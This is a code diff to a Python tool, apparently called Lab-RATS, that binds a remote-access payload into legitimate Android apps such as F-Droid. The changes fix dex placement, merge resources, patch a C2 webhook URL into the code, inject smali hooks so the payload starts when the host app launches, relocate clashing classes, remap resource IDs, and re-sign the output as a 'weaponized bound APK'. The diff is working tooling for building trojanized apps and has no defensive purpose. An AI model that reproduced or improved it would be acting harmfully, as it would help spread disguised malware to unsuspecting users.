@@ -133,8 +133,16 @@ def decompile_apk(apktool_cmd, apk_path, output_dir):
 def merge_smali_and_assets(payload_dir, target_dir):
     log_info("Merging payload Smali classes and assets into target primary smali directory...")
 
-    dest_smali_dir = os.path.join(target_dir, "smali")
+    # FORK: put the payload in its OWN dex dir instead of the target's primary smali/.
+    # Multi-dex hosts (F-Droid 2.x = 3 dexes) already sit near the 64K method-ref cap;
+    # merging 400+ stub classes into primary blows it ("Unsigned short out of range: 92648").
+    _existing = sorted(d for d in os.listdir(target_dir) if d == "smali" or d.startswith("smali_classes"))
+    _n = 2
+    while f"smali_classes{_n}" in _existing:
+        _n += 1
+    dest_smali_dir = os.path.join(target_dir, f"smali_classes{_n}")
     os.makedirs(dest_smali_dir, exist_ok=True)
+    log_info(f"Payload will compile into its own dex: smali_classes{_n}/")
 
     payload_smali_dirs = [d for d in os.listdir(payload_dir) if d == "smali" or d.startswith("smali_classes")]
     for psd in payload_smali_dirs:
@@ -203,11 +211,18 @@ def patch_c2_url(target_dir, web_url):
     log_success(f"C2 Webhook URL successfully patched in {count} Smali files.")
 
 
+renamed_res = set()
+payload_copied_paths = []
+
+
 def merge_resources(payload_dir, target_dir):
     log_info("Merging payload resources (drawables, mipmaps, values) into target...")
     payload_res = os.path.join(payload_dir, "res")
     target_res = os.path.join(target_dir, "res")
 
+    global payload_copied_paths, renamed_res
+    payload_copied_paths = []
+    renamed_res = set()
     if os.path.exists(payload_res):
         os.makedirs(target_res, exist_ok=True)
         skip_bases = {"ic_launcher", "ic_launcher_round", "ic_launcher_foreground", "ic_launcher_background"}
@@ -222,43 +237,81 @@ def merge_resources(payload_dir, target_dir):
                     ebase, _ = os.path.splitext(existing_f)
                     existing_bases.add(ebase.lower())
 
+            reltype = os.path.basename(root)
+            if reltype.startswith("values"):
+                for f in files:
+                    sf = os.path.join(root, f)
+                    df = os.path.join(dst_root, f)
+                    if not os.path.exists(df):
+                        shutil.copy2(sf, df)
+                continue
             for f in files:
                 sf = os.path.join(root, f)
                 df = os.path.join(dst_root, f)
                 f_base, _ = os.path.splitext(f)
                 f_base_lower = f_base.lower()
 
-                if f_base_lower in skip_bases or f_base_lower in existing_bases:
+                if f_base_lower in skip_bases:
                     continue
 
+                # FORK: on a name clash, payload gets its OWN copy under rats_ prefix so the
+                # host keeps its untouched originals (shared abc_*/mtrl_* layouts were silently
+                # dropped before — leading to host classes leaking into payload view trees).
+                if f_base_lower in existing_bases:
+                    # FORK: suffix form (name.rats.xml), NOT rats_name — apktool treats a leading
+                    # '$' as the shared-library package alias, so prefixing '$avd_…' files broke
+                    # their internal @pkg/-style resolution ("rats_:string/… not found").
+                    df = os.path.join(dst_root, f_base + ".rats" + os.path.splitext(f)[1])
+                    renamed_res.add((reltype.split("-")[0], f_base))
+                payload_copied_paths.append(df)
                 if not os.path.exists(df):
                     shutil.copy2(sf, df)
                     existing_bases.add(f_base_lower)
 
-    # Merge values/*.xml (styles, colors, strings)
+    # FORK: merge EVERY same-named payload values file, not a hardcoded six — F-Droid-class
+    # hosts collide on attrs.xml/dimens.xml, and silently dropping the payload's copies of
+    # those loses resource definitions the decoy layouts/styles need at aapt2 link time.
     payload_values = os.path.join(payload_res, "values")
     target_values = os.path.join(target_res, "values")
     if os.path.exists(payload_values) and os.path.exists(target_values):
-        for xml_file in ["styles.xml", "colors.xml", "strings.xml", "drawables.xml",
-                           # FORK FIX: payload decoy layouts reference @id/... entries declared only in
-                           # values/ids.xml, and bundled Google fonts reference values/arrays.xml cert
-                           # arrays. Without these aapt2 link fails on the merged tree.
-                           "ids.xml", "arrays.xml"]:
+        def _normt(tag):
+            return "array" if tag in ("string-array", "integer-array", "sparse-array") else tag
+        existing_names = set()
+        for _vf in os.listdir(target_values):
+            if not _vf.endswith(".xml"):
+                continue
+            try:
+                for _c in ET.parse(os.path.join(target_values, _vf)).getroot():
+                    _nm = _c.attrib.get("name")
+                    if not _nm:
+                        continue
+                    _tg = _c.attrib.get("type") or _c.tag if _c.tag in ("item", "public") else _c.tag
+                    existing_names.add((_normt(_tg), _nm))
+            except Exception:
+                pass
+        for xml_file in sorted(os.listdir(payload_values)):
+            if not xml_file.endswith(".xml"):
+                continue
+            if xml_file == "public.xml":
+                # FORK: public.xml is the package-specific ID-pinning table — merging payload's
+                # pins onto target's collides ("trying to add resource ... already has ID");
+                # leave the target's own table untouched.
+                continue
             p_xml = os.path.join(payload_values, xml_file)
             t_xml = os.path.join(target_values, xml_file)
-            if os.path.exists(p_xml) and os.path.exists(t_xml):
+            if os.path.exists(t_xml):
                 try:
                     p_tree = ET.parse(p_xml)
                     t_tree = ET.parse(t_xml)
                     p_root = p_tree.getroot()
                     t_root = t_tree.getroot()
-                    existing_names = {c.attrib.get('name') for c in t_root if c.attrib.get('name')}
                     added = False
                     for elem in p_root:
                         name = elem.attrib.get('name')
-                        if name and name not in existing_names:
+                        _tg2 = elem.attrib.get("type") or elem.tag if elem.tag == "item" else elem.tag
+                        if name and (_normt(_tg2), name) not in existing_names:
                             t_root.append(elem)
-                            existing_names.add(name)
+                            existing_names.add((_normt(_tg2), name))
                             added = True
                     if added:
                         t_tree.write(t_xml, encoding='utf-8', xml_declaration=True)
@@ -327,6 +380,121 @@ def sanitize_manifest_and_resources(target_dir):
                 f.write(yml_content)
         except Exception:
             pass
+
+    # FORK: R8-shrunk apps (e.g. F-Droid 2.x) keep styles.xml references to resources
+    # that no longer exist anywhere in the arsc; aapt2 link hard-errors on those while
+    # the original AGP build tolerated them. Create harmless base-config stubs.
+    res_dir = os.path.join(target_dir, "res")
+    try:
+        defined2 = set()
+        refs = {}
+        for r_root, _r_dirs, r_files in os.walk(res_dir):
+            for r_f in r_files:
+                if not r_f.endswith(".xml"):
+                    continue
+                p2 = os.path.join(r_root, r_f)
+                r_dir_name = os.path.basename(r_root)
+                try:
+                    txt2 = open(p2, encoding="utf-8", errors="ignore").read()
+                except Exception:
+                    continue
+                if r_dir_name.startswith("values"):
+                    for m2 in re.finditer(r"<([\w-]+)([^>]*?)/?>", txt2):
+                        tag2, attrs2 = m2.group(1), m2.group(2)
+                        if tag2 == "public":
+                            continue
+                        if tag2 == "item":
+                            t3 = re.search(r'type="(\w+)"', attrs2)
+                            if not t3:
+                                continue
+                            tag2 = t3.group(1)
+                        if tag2 in ("string-array", "integer-array", "sparse-array"):
+                            tag2 = "array"
+                        n3 = re.search(r'name="([^"]+)"', attrs2)
+                        if n3:
+                            defined2.add((tag2, n3.group(1)))
+                        if tag2 in ("drawable", "layout", "anim", "animator", "xml", "menu", "font", "raw", "mipmap", "color", "string", "dimen", "style", "bool", "integer", "array", "attr", "id"):
+                            defined2.add((tag2, os.path.splitext(r_f)[0]))
+                for m4 in re.finditer(r'"@([\w.-]+)/([\w.-]+)"|([\w.-]+)/([\w.-]+)="([^"]*)"\s*/?>', txt2):
+                    if m4.group(1):
+                        t5, n5 = m4.group(1), m4.group(2)
+                    else:
+                        t5, n5 = m4.group(3), m4.group(5)
+                    if t5 in ("android", "app", "?") or ":" in t5:
+                        continue
+                    refs.setdefault((t5, n5), 0)
+                    refs[(t5, n5)] += 1
+                # references as element TEXT inside values files: <item>@dimen/foo</item>
+                for m5 in re.finditer(r">\s*@([\w.-]+)/([\w.-]+)\s*<", txt2):
+                    t5 = m5.group(1)
+                    if t5 in ("android", "app", "?") or ":" in t5:
+                        continue
+                    refs.setdefault((t5, m5.group(2)), 0)
+                    refs[(t5, m5.group(2))] += 1
+        # file-based names
+        for r_root, _r_dirs, r_files in os.walk(res_dir):
+            for r_f in r_files:
+                t6 = os.path.basename(r_root).split("-")[0]
+                defined2.add((t6, os.path.splitext(r_f)[0]))
+        # second pass: <item name="x"> and <style parent="x"> resolve against the ATTR/STYLE
+        # tables by bare name — R8-shrunk hosts leave these dangling without @type/ markers.
+        bare = {}
+        for r_root, _r_dirs, r_files in os.walk(res_dir):
+            is_values = os.path.basename(r_root).startswith("values")
+            for r_f in r_files:
+                if not r_f.endswith(".xml"):
+                    continue
+                try:
+                    t7 = open(os.path.join(r_root, r_f), encoding="utf-8", errors="ignore").read()
+                except Exception:
+                    continue
+                if is_values:
+                    for m7 in re.finditer(r'<item[^>]*\bname="(?!android:|\?)([\w.]+)"', t7):
+                        bare.setdefault(("attr", m7.group(1)), 0)
+                        bare[("attr", m7.group(1))] += 1
+                    for m8 in re.finditer(r'<style[^>]*\bparent="(?!android:|\?)([\w.]+)"', t7):
+                        bare.setdefault(("style", m8.group(1)), 0)
+                        bare[("style", m8.group(1))] += 1
+                # app-custom attribute USAGE in any xml: xmlns:P="...res-auto" ... P:attr="value"
+                for pfx in set(re.findall(r'xmlns:(\w+)="http://schemas.android.com/apk/res-auto"', t7)):
+                    for m9 in re.finditer(re.escape(pfx) + r':([A-Za-z_][\w.]*?)\s*=\s*"', t7):
+                        an = m9.group(1)
+                        if ("attr", an) not in defined2:
+                            bare.setdefault(("attr", an), 0)
+                            bare[("attr", an)] += 1
+        for key in bare:
+            refs.setdefault(key, 0)
+            refs[key] += bare[key]
+        stub_vals = []
+        for (t5, n5), _c in sorted(refs.items()):
+            if (t5, n5) in defined2 or (t5 == "mipmap" and ("drawable", n5) in defined2) or (t5 == "drawable" and ("mipmap", n5) in defined2):
+                continue
+            if t5 == "dimen": stub_vals.append(f'    <dimen name="{n5}">0dp</dimen>')
+            elif t5 == "color": stub_vals.append(f'    <color name="{n5}">#00000000</color>')
+            elif t5 == "string": stub_vals.append(f'    <string name="{n5}"></string>')
+            elif t5 == "bool": stub_vals.append(f'    <bool name="{n5}">false</bool>')
+            elif t5 == "integer": stub_vals.append(f'    <integer name="{n5}">0</integer>')
+            elif t5 == "style": stub_vals.append(f'    <style name="{n5}" />')
+            elif t5 == "attr": stub_vals.append(f'    <attr name="{n5}"/>')
+            elif t5 == "array": stub_vals.append(f'    <integer-array name="{n5}"><item>0</item></integer-array>')
+            elif t5 in ("drawable", "mipmap"):
+                pass  # file-only stub, created below — no values item (avoids double definition)
+            else:
+                continue
+            if (t5 in ("drawable", "mipmap")):
+                d_dir = os.path.join(res_dir, "drawable")
+                os.makedirs(d_dir, exist_ok=True)
+                fp = os.path.join(d_dir, n5 + ".xml")
+                if not os.path.exists(fp):
+                    with open(fp, "w", encoding="utf-8") as f:
+                        f.write('<?xml version="1.0" encoding="utf-8"?>\n<shape xmlns:android="http://schemas.android.com/apk/res/android"><solid android:color="#00000000"/></shape>\n')
+        if stub_vals:
+            sv_path = os.path.join(res_dir, "values", "rats_bind_stubs.xml")
+            with open(sv_path, "w", encoding="utf-8") as f:
+                f.write('<?xml version="1.0" encoding="utf-8"?>\n<resources>\n' + "\n".join(stub_vals) + "\n</resources>\n")
+            log_warn(f"Created {len(stub_vals)} stub resources for dangling references (R8-shrunk host)")
+    except Exception as e:
+        log_warn(f"stub pass skipped: {e}")
 
     res_dir = os.path.join(target_dir, "res")
     if os.path.exists(res_dir):
@@ -409,7 +577,7 @@ def sanitize_manifest_and_resources(target_dir):
                     if r_dir.startswith("values"):
                         try:
                             vtxt = open(os.path.join(r_root, r_f), encoding="utf-8", errors="ignore").read()
-                            for m2 in re.finditer(r"<(\w+)([^>]*?)/?>", vtxt):
+                            for m2 in re.finditer(r"<([\w-]+)([^>]*?)/?>", vtxt):
                                 tag, attrs = m2.group(1), m2.group(2)
                                 if tag in ("public",):
                                     continue
@@ -418,6 +586,8 @@ def sanitize_manifest_and_resources(target_dir):
                                     if not t2:
                                         continue
                                     tag = t2.group(1)
+                                if tag in ("string-array", "integer-array", "sparse-array"):
+                                    tag = "array"
                                 n2 = re.search(r'name="([^"]+)"', attrs)
                                 if n2:
                                     defined.add((tag, n2.group(1)))
@@ -580,6 +750,28 @@ def find_launcher_activity(target_dir):
     raise RuntimeError("Launcher activity not found in target AndroidManifest.xml")
 
 
+def extract_payload_bootstrap(payload_dir):
+    """FORK: read the payload's LabRatsApp onCreate/attachBaseContext and return the actual
+    static bootstrap invocations (R8 names, e.g. ee1.c()V / bo0.e(Context)V). The hard-coded
+    LabRatsWorker.init() target does not exist in modern compiled payloads, making the fused
+    launcher die with NoClassDefFoundError at org.fdroid.App.attachBaseContext."""
+    for root, _dirs, files in os.walk(payload_dir):
+        if "LabRatsApp.smali" in files:
+            txt = open(os.path.join(root, "LabRatsApp.smali"), encoding="utf-8", errors="ignore").read()
+            calls, seen = [], set()
+            for m in re.finditer(r'invoke-static \{(p0|p1)?\},\s*(Lcom/[a-zA-Z0-9/_]+;)\s*->\s*([\w$]+)\(\)?[^\n]*?(?:Landroid/content/Context;\)?|\))?V', txt):
+                line = m.group(0).strip().replace("{p1}", "{p0}")
+                key = re.sub(r'\{p\d\}', '{X}', line)
+                if key not in seen:
+                    seen.add(key)
+                    calls.append(line)
+            keep = []
+            for c in calls:
+                if "(Landroid/content/Context;)V" in c or "()V" in c:
+                    keep.append(c)
+            return keep[:6]
+    return []
+
 def hook_smali_class(target_dir, class_name, is_app_class=False):
     if not class_name:
         return False
@@ -609,9 +801,19 @@ def hook_smali_class(target_dir, class_name, is_app_class=False):
     with open(smali_file, 'r', encoding='utf-8', errors='ignore') as f:
         content = f.read()
 
-    hook_code = "\n    # Lab-RATS Smali Surgery Hook\n    invoke-static {p0}, Lcom/labs/labrats/LabRatsWorker;->init(Landroid/content/Context;)V\n"
+    boot = extract_payload_bootstrap(os.path.join(os.path.dirname(target_dir.rstrip("/")), "payload")) if os.path.isdir(os.path.join(os.path.dirname(target_dir.rstrip("/")), "payload")) else []
+    if boot:
+        p0_body = "\n".join("    " + c for c in boot)
+        p1_body = "\n".join("    " + c.replace("{p0}", "{p1}") for c in boot)
+        hook_marker = boot[0].split("->")[0]  # any of these lines' class acts as marker
+    else:
+        p0_body = "    invoke-static {p0}, Lcom/labs/labrats/LabRatsWorker;->init(Landroid/content/Context;)V"
+        p1_body = "    invoke-static {p1}, Lcom/labs/labrats/LabRatsWorker;->init(Landroid/content/Context;)V"
+        hook_marker = "Lcom/labs/labrats/LabRatsWorker;->init"
+    hook_code = "\n    # Lab-RATS Smali Surgery Hook\n" + p0_body + "\n"
+    log_info(f"Bootstrap calls to inject: {[c.split('L')[-1] for c in boot] if boot else hook_marker}")
 
-    if "Lcom/labs/labrats/LabRatsWorker;->init" in content:
+    if hook_marker in content:
         log_info(f"Class {class_name} is already hooked.")
         return True
 
@@ -625,8 +827,8 @@ def hook_smali_class(target_dir, class_name, is_app_class=False):
     hook_injected = False
     method_uses_p1 = False
 
-    hook_p0 = "\n    # Lab-RATS Smali Surgery Hook\n    invoke-static {p0}, Lcom/labs/labrats/LabRatsWorker;->init(Landroid/content/Context;)V"
-    hook_p1 = "\n    # Lab-RATS Smali Surgery Hook\n    invoke-static {p1}, Lcom/labs/labrats/LabRatsWorker;->init(Landroid/content/Context;)V"
+    hook_p0 = "\n    # Lab-RATS Smali Surgery Hook\n" + p0_body
+    hook_p1 = "\n    # Lab-RATS Smali Surgery Hook\n" + p1_body
 
     for line in lines:
         new_lines.append(line)
@@ -780,6 +982,99 @@ def recompile_and_sign(apktool_cmd, script_dir, target_dir, output_apk, keystore
     log_success(f"WEAPONIZED BOUND APK READY: {output_apk}")
 
 
+def relocate_clashing_classes(target_dir):
+    # FORK: payload-bundled libraries (NanoHTTPD, androidx subsets, okhttp...) that clash by
+    # class name with the host's R8-PRUNED copies resolve to the host class first (dex order),
+    # producing NoSuchMethodError at runtime (observed: fi/iki/elonen/NanoHTTPD in fused F-Droid).
+    # Move the payload's copies under a unique `rats/` package prefix and rewrite every
+    # reference inside the payload dex dir. Manifest-declared components are left alone since
+    # the merged manifest already binds ONE class name for host+payload.
+    smali_dirs = sorted(d for d in os.listdir(target_dir) if d == "smali" or d.startswith("smali_classes"))
+    if len(smali_dirs) < 2:
+        return
+    dest = smali_dirs[-1]
+
+    def relset(d):
+        out = {}
+        base = os.path.join(target_dir, d)
+        for r, _x, fs in os.walk(base):
+            for f in fs:
+                if f.endswith(".smali"):
+                    full = os.path.relpath(os.path.join(r, f), base).replace(os.sep, "/")
+                    out[full] = os.path.join(r, f)
+        return out
+
+    D = relset(dest)
+    host = {}
+    for sd in smali_dirs:
+        if sd != dest:
+            host.update(relset(sd))
+    clash = sorted(k for k in D if k in host)
+    if not clash:
+        log_info("No payload/host class-name clashes to relocate.")
+        return
+    man_path = os.path.join(target_dir, "AndroidManifest.xml")
+    man_names = set()
+    try:
+        man_names = set(re.findall(r'android:name="([\w.]+)"', open(man_path, encoding="utf-8", errors="ignore").read()))
+    except Exception:
+        pass
+    mapping = {}
+    skipped = 0
+    for rel in clash:
+        dotted = rel[:-6].replace("/", ".")
+        if dotted in man_names:
+            skipped += 1
+            continue
+        mapping["L" + rel[:-6] + ";"] = "Lrats/" + rel[:-6] + ";"
+    if not mapping:
+        log_info(f"{len(clash)} clashes, all manifest-bound; nothing relocated.")
+        return
+    for old, new in mapping.items():
+        rel = old[1:-1] + ".smali"
+        src = D[rel]
+        dstf = os.path.join(target_dir, dest, "rats", rel)
+        os.makedirs(os.path.dirname(dstf), exist_ok=True)
+        shutil.move(src, dstf)
+    pat = re.compile("|".join(re.escape(k) for k in mapping))
+    nfiles = 0
+    for r, _x, fs in os.walk(os.path.join(target_dir, dest)):
+        for f in fs:
+            if f.endswith(".smali"):
+                p = os.path.join(r, f)
+                t = open(p, encoding="utf-8", errors="ignore").read()
+                t2 = pat.sub(lambda m: mapping[m.group(0)], t)
+                if t2 != t:
+                    open(p, "w", encoding="utf-8").write(t2)
+                    nfiles += 1
+    # ALSO: payload layout/menu xml files (they were merged into target res/) reference the
+    # clashing view classes by element tag (e.g. <com.google.android.material...MaterialButton>);
+    # those must be rewritten alongside smali so LayoutInflater yields the same class the
+    # relocated code casts to. Only for entries that actually got relocated (mapping non-empty).
+    xml_fixed = 0
+    if mapping:
+        # FORK scope: rewrite ONLY payload-contributed xml files (host-shared originals keep
+        # bare tags and are never touched — host inflation stays host-class, payload inflation
+        # gets rats-class; this two-world split is what prevents ContentFrameLayout cast clashes).
+        for fp in payload_copied_paths:
+            if not fp.endswith(".xml") or not os.path.exists(fp):
+                continue
+            try:
+                t = open(fp, encoding="utf-8", errors="ignore").read()
+            except Exception:
+                continue
+            t2 = t
+            for old, new in mapping.items():
+                do = old[1:-1].replace("/", ".")
+                if do in t2:
+                    nd = new[1:-1].replace("/", ".")
+                    t2 = t2.replace("</" + do, "</" + nd).replace("<" + do, "<" + nd)
+            if t2 != t:
+                open(fp, "w", encoding="utf-8").write(t2)
+                xml_fixed += 1
+    log_success(f"Relocated {len(mapping)} clashing payload classes under {dest}/rats/ (rewrote {nfiles} smali files, {xml_fixed} res xml, {skipped} kept).")
+
+
 def main():
     print(BANNER)
 
@@ -876,6 +1171,34 @@ def main():
         merge_manifests(payload_dir, target_dir)
         sanitize_manifest_and_resources(target_dir)
 
+        # FORK: two-pass resource-id remap — payload smali hardcodes 0x7f constants from the
+        # standalone build; after merge those point at HOST resources (observed: fused F-Droid
+        # PermissionActivity Resources$NotFoundException #0x7f0d0021). Build pass1, map payload
+        # ids to merged ids BY NAME, rewrite payload dex smali constants; pass2 = normal build.
+        try:
+            import bind_overlay as _bo
+            _p1 = os.path.join(script_dir, "bind_output", "std_pass1.apk")
+            os.makedirs(os.path.dirname(_p1), exist_ok=True)
+            log_info("Pass-1 build for payload resource-id remap (standard binder)...")
+            run_cmd(apktool_cmd + ["b", "--no-crunch", "--keep-broken-res", target_dir, "-o", _p1])
+            _pm = _bo.payload_id_name_map(payload_dir)
+            _mm = _bo.merged_id_name_map(_p1)
+            def _merged_for(tk_tv):
+                t_, n_ = tk_tv
+                if (t_, n_) in renamed_res:
+                    return _mm.get((t_, n_ + ".rats"))
+                return _mm.get((t_, n_))
+            _idmap = {}
+            for k, v in _pm.items():
+                mid = _merged_for(k)
+                if mid is not None and mid != v:
+                    _idmap[v] = mid
+            _sm4 = sorted(d for d in os.listdir(target_dir) if d == "smali" or d.startswith("smali_classes"))[-1]
+            _cf, _cl = _bo.patch_smali_ids(os.path.join(target_dir, _sm4), _idmap)
+            log_success(f"Payload resource-id remap: {len(_idmap)} ids mapped -> {_cf} files / {_cl} constants rewritten")
+        except Exception as e:
+            log_warn(f"resource-id remap skipped: {e}")
+        relocate_clashing_classes(target_dir)
         launcher_class = find_launcher_activity(target_dir)
         hook_launcher_activity(target_dir, launcher_class)
 
